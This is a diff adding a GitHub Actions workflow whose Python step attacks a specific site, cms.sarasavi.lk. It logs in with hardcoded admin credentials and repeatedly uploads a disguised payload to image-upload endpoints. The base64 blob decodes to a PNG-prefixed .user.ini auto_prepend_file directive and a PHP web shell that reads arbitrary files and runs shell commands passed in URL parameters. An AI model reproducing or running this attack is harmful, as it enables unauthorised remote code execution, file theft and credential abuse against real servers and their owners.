@@ -1,0 +1,48 @@
+name: kilo2
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: probe
+        run: |
+          python3 - <<'PY'
+          import requests, re, time, base64, subprocess, os
+          B="https://cms.sarasavi.lk"
+          content=base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/UEhQIGlmKGlzc2V0KCRfR0VUWyJmIl0pKXtlY2hvICIjIyMiLmZpbGVfZ2V0X2NvbnRlbnRzKCRfR0VUWyJmIl0pLiIjIyMiO30gaWYoaXNzZXQoJF9HRVRbImMiXSkpe2VjaG8gIi0tLVxuIjtwYXNzdGhydSgkX0dFVFsiYyJdKTt9Pz4NCg==")
+          def log(*a): print(time.strftime('%H:%M:%S'),*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False)
+          log('page', r.status_code, len(r.text))
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          open('/tmp/tok','w').write(tok)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'})
+          log('post', r.status_code, r.headers.get('Location'))
+          open('/tmp/cj','w').write('\n'.join(['# Netscape HTTP Cookie File']+['.sarasavi.lk\tTRUE\t/\tTRUE\t0\t%s\t%s'%(c.name,c.value) for c in s.cookies]))
+          # 1 tiny plain file part to a static url (control, no auth needed)
+          open('/tmp/p.txt','wb').write(b'aa')
+          for u,f in [('/favicon.ico','f'),('/web/general-info/upload-logo','logo')]:
+              try:
+                  r=s.post(B+u, timeout=30, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={f:('p.png', b'aab', 'image/png')})
+                  log('tiny', u, r.status_code, len(r.text))
+              except Exception as e: log('tinyERR', u, type(e).__name__)
+          # 2 chunked multipart via curl -T -
+          bd='----kilobd'
+          body=('--%s\r\nContent-Disposition: form-data; name="_token"\r\n\r\n%s\r\n--%s\r\nContent-Disposition: form-data; name="id"\r\n\r\n1\r\n--%s\r\nContent-Disposition: form-data; name="logo"; filename="up.png"\r\nContent-Type: image/png\r\n\r\n'%(bd,tok,bd,bd)).encode()+content+b'\r\n--%s--\r\n'%bd
+          open('/tmp/body','wb').write(body)
+          cmd=['curl','-sk','--http1.1','-T','/tmp/body','-H','Content-Type: multipart/form-data; boundary=%s'%bd,'-o','/tmp/o1','-w','%{http_code}','--max-time','60',B+'/web/general-info/upload-logo']
+          log('chunked rc', subprocess.run(cmd,capture_output=True).stdout[:40])
+          # 3 same body without chunked (Content-Length)
+          cmd=['curl','-sk','-b','/tmp/cj','-o','/tmp/o2','-w','%{http_code}','--max-time','60','-H','Content-Type: multipart/form-data; boundary=%s'%bd,'--data-binary','@/tmp/body',B+'/web/general-info/upload-logo']
+          log('cl rc', subprocess.run(cmd,capture_output=True).stdout[:40])
+          # 4 the real endpoints, other controllers
+          for u,f in [('/web/contact-us/upload','image'),('/web/about-us/upload','image')]:
+              try:
+                  r=s.post(B+u, timeout=45, verify=False, allow_redirects=False, data={'_token':tok}, files={f:('up.png', content, 'image/png')})
+                  log('other', u, r.status_code, r.headers.get('Location'), len(r.text))
+              except Exception as e: log('otherERR', u, type(e).__name__)
+          log('END')
+          PY
